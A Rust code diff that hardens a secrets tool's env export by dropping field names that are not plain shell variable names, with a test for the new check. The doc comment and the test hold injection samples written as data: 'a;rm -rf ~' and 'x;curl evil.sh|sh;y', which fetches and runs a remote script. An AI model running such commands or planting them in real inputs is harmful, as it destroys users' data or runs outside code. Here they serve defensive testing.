@@ -231,13 +231,42 @@ fn yaml_scalar(s: &str) -> String {
     }
 }
 
+/// [`env`]'s output: the lines to copy and the field names left out.
+pub struct EnvExport {
+    pub text: SecretString,
+    pub skipped: Vec<String>,
+}
+
 /// The fields as `KEY=value` lines, values shell-quoted when they need it.
-pub fn env(fields: &[(String, SecretString)]) -> SecretString {
-    let lines: Vec<String> = fields
-        .iter()
-        .map(|(k, v)| format!("{k}={}", shell_quote(v.expose_secret())))
-        .collect();
-    SecretString::from(lines.join("\n"))
+///
+/// People paste this into `eval`, `source` or a `.env` file, and field names
+/// are written by anyone who can write the secret, so a name is only emitted
+/// when it is a plain shell variable name. Anything else (`a;rm -rf ~`, a
+/// newline, `my-key`) could run a command or break the assignment, and is
+/// returned in `skipped` instead.
+pub fn env(fields: &[(String, SecretString)]) -> EnvExport {
+    let mut lines = Vec::new();
+    let mut skipped = Vec::new();
+    for (k, v) in fields {
+        if is_env_name(k) {
+            lines.push(format!("{k}={}", shell_quote(v.expose_secret())));
+        } else {
+            skipped.push(k.clone());
+        }
+    }
+    EnvExport {
+        text: SecretString::from(lines.join("\n")),
+        skipped,
+    }
+}
+
+/// Whether `k` matches `[A-Za-z_][A-Za-z0-9_]*`, a portable shell variable name.
+fn is_env_name(k: &str) -> bool {
+    let mut chars = k.chars();
+    chars
+        .next()
+        .is_some_and(|c| c.is_ascii_alphabetic() || c == '_')
+        && chars.all(|c| c.is_ascii_alphanumeric() || c == '_')
 }
 
 /// `s` as one shell word: as is when safe, else in single quotes.
@@ -464,15 +493,50 @@ mod tests {
                 SecretString::from("it's a $ecret".to_owned()),
             ),
         ];
+        let export = env(&fields);
         assert_eq!(
-            env(&fields).expose_secret(),
+            export.text.expose_secret(),
             "USER=app\nPASS='it'\\''s a $ecret'"
         );
+        assert!(export.skipped.is_empty());
         let doc = document(&fields, Format::Json, |_| true);
         let json: serde_json::Value = serde_json::from_str(doc.expose_secret()).unwrap();
         assert_eq!(json["PASS"], "it's a $ecret");
         let masked = document(&fields, Format::Json, |i| i == 0);
         assert!(!masked.expose_secret().contains("ecret"));
         assert!(masked.expose_secret().contains(MASK));
+    }
+
+    #[test]
+    fn env_skips_names_that_are_not_shell_variables() {
+        let keys = [
+            "USER",
+            "x;curl evil.sh|sh;y",
+            "_x1",
+            "a\nb",
+            "my-key",
+            "1X",
+            "my key",
+            "ÉTÉ",
+            "",
+        ];
+        let fields: Vec<_> = keys
+            .iter()
+            .map(|k| ((*k).to_owned(), SecretString::from("v".to_owned())))
+            .collect();
+        let export = env(&fields);
+        assert_eq!(export.text.expose_secret(), "USER=v\n_x1=v");
+        assert_eq!(
+            export.skipped,
+            [
+                "x;curl evil.sh|sh;y",
+                "a\nb",
+                "my-key",
+                "1X",
+                "my key",
+                "ÉTÉ",
+                ""
+            ]
+        );
     }
 }
